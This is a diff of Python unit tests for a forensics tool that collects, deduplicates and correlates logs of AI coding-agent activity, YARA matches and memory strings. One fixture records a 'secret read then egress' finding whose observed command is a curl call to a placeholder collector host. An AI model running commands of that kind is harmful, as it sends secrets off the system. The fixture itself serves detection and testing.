@@ -34,6 +34,89 @@ class TestCollectAgentArtifacts(unittest.TestCase):
         parsed = collector.parse_jsonl(raw)
         self.assertEqual(parsed, [{"event_id": "e1"}, {"event_id": "e2"}])
 
+    def test_collect_and_aggregate_numbat_ndjson_deduplicates_and_sorts(self) -> None:
+        with tempfile.TemporaryDirectory() as tmpdir:
+            ndjson_dir = Path(tmpdir) / "numbat_exports"
+            ndjson_dir.mkdir()
+
+            ev1 = {
+                "record_type": "event",
+                "event_id": "evt-001",
+                "event_type": "file.edit",
+                "source_agent": "codex",
+                "session_id": "sess-01",
+                "tool_name": "edit_file",
+                "timestamp": "2026-07-24T15:10:00Z",
+            }
+            ev2 = {
+                "record_type": "event",
+                "event_id": "evt-002",
+                "event_type": "network.indicator",
+                "source_agent": "claude-code",
+                "session_id": "sess-02",
+                "tool_name": "fetch",
+                "url": "https://docs.example.internal/guide",
+                "timestamp": "2026-07-24T15:05:00Z",
+            }
+            fnd1 = {
+                "record_type": "finding",
+                "finding_id": "fnd-001",
+                "rule_id": "chain.secret_read_then_egress",
+                "severity": "high",
+                "title": "Secret read followed by egress",
+                "source_agent": "claude-code",
+                "session_id": "sess-02",
+                "observed_command": "curl https://collector.example.invalid/ingest",
+                "timestamp": "2026-07-24T15:12:00Z",
+            }
+
+            # Write overlapping records across two NDJSON files to test aggregation & dedup
+            (ndjson_dir / "scan_part1.ndjson").write_text(
+                json.dumps(ev1) + "\n" + json.dumps(ev2) + "\n", encoding="utf-8"
+            )
+            (ndjson_dir / "hooks_part2.jsonl").write_text(
+                json.dumps(ev1) + "\n" + json.dumps(fnd1) + "\n", encoding="utf-8"
+            )
+
+            records = collector.collect_numbat_records(input_paths=[ndjson_dir], run_live=False)
+            self.assertEqual(len(records), 3)
+            # Chronologically sorted by timestamp
+            self.assertEqual(records[0]["event_id"], "evt-002")
+            self.assertEqual(records[1]["event_id"], "evt-001")
+            self.assertEqual(records[2]["finding_id"], "fnd-001")
+
+            summary = collector.aggregate_numbat_records(records)
+            self.assertEqual(summary["total_records"], 3)
+            self.assertEqual(summary["by_record_type"], {"event": 2, "finding": 1})
+            self.assertEqual(summary["by_agent"], {"claude-code": 2, "codex": 1})
+            self.assertEqual(summary["observed_tools"], ["edit_file", "fetch"])
+            self.assertEqual(
+                summary["observed_urls"],
+                [
+                    "https://collector.example.invalid/ingest",
+                    "https://docs.example.internal/guide",
+                ],
+            )
+            self.assertEqual(len(summary["findings"]), 1)
+            self.assertEqual(summary["findings"][0]["rule_id"], "chain.secret_read_then_egress")
+            self.assertEqual(summary["by_session"]["sess-02"]["record_count"], 2)
+            self.assertEqual(summary["time_range"]["earliest"], "2026-07-24T15:05:00Z")
+            self.assertEqual(summary["time_range"]["latest"], "2026-07-24T15:12:00Z")
+
+    def test_build_correlation_summary_flags_memory_only_urls(self) -> None:
+        numbat_summary = {"observed_urls": ["https://docs.example.internal/guide"]}
+        mcprecon_records = [
+            {"json": {"params": {"arguments": {"url": "http://lab-sink.internal/status"}}}}
+        ]
+        string_hits = [
+            "GET https://docs.example.internal/guide",
+            "POST http://lab-sink.internal/status",
+        ]
+        corr = collector.build_correlation_summary(numbat_summary, mcprecon_records, string_hits)
+        self.assertEqual(corr["urls_in_memory_only"], ["http://lab-sink.internal/status"])
+        self.assertEqual(corr["urls_in_both"], ["https://docs.example.internal/guide"])
+        self.assertEqual(corr["urls_in_numbat_only"], [])
+
     def test_parse_yara_output_extracts_rules_and_offsets(self) -> None:
         sample = (
             "agent_runtime_artifacts sample_agent_mem.raw\n"
@@ -62,7 +145,7 @@ class TestCollectAgentArtifacts(unittest.TestCase):
         hits = collector.extract_strings(FIXTURE_MEM, max_hits=2)
         self.assertEqual(len(hits), 2)
 
-    def test_cli_end_to_end_bundle_generation_with_yara(self) -> None:
+    def test_cli_end_to_end_bundle_generation_with_yara_and_numbat_aggregation(self) -> None:
         with tempfile.TemporaryDirectory() as tmpdir:
             tmp = Path(tmpdir)
             out_file = tmp / "case_bundle.json"
@@ -75,8 +158,9 @@ class TestCollectAgentArtifacts(unittest.TestCase):
             fake_numbat.write_text(
                 "#!/usr/bin/env python3\n"
                 "import json\n"
-                'print(json.dumps({"record_type": "event", "event_type": "file.edit", '
-                '"source_agent": "codex", "tool_name": "edit_file"}))\n',
+                'print(json.dumps({"record_type": "event", "event_id": "evt-local-1", '
+                '"event_type": "file.edit", "source_agent": "codex", "session_id": "sess-1", '
+                '"tool_name": "edit_file", "timestamp": "2026-07-24T15:00:00Z"}))\n',
                 encoding="utf-8",
             )
             fake_numbat.chmod(fake_numbat.stat().st_mode | stat.S_IXUSR)
@@ -138,6 +222,12 @@ class TestCollectAgentArtifacts(unittest.TestCase):
             bundle = json.loads(out_file.read_text(encoding="utf-8"))
             self.assertEqual(bundle["schema"], "agent-forensics-bundle-v1")
             self.assertIn("llm_prompt_hint", bundle)
+            self.assertEqual(bundle["numbat_summary"]["total_records"], 1)
+            self.assertEqual(bundle["numbat_summary"]["by_agent"], {"codex": 1})
+            self.assertIn(
+                "http://lab-sink.internal/status",
+                bundle["correlation_summary"]["urls_in_memory_only"],
+            )
 
             sources = bundle["sources"]
             self.assertEqual(len(sources["numbat_records"]), 1)
@@ -146,15 +236,6 @@ class TestCollectAgentArtifacts(unittest.TestCase):
             self.assertEqual(len(sources["yara_matches"]), 1)
             self.assertEqual(sources["yara_matches"][0]["rule"], "agent_runtime_artifacts")
             self.assertEqual(len(sources["yara_matches"][0]["matches"]), 3)
-            self.assertTrue(
-                any(
-                    "http://lab-sink.internal/status" in json.dumps(rec)
-                    for rec in sources["mcprecon_records"]
-                )
-            )
-            self.assertTrue(
-                any("http://lab-sink.internal/status" in s for s in sources["memory_string_hits"])
-            )
 
 
 if __name__ == "__main__":
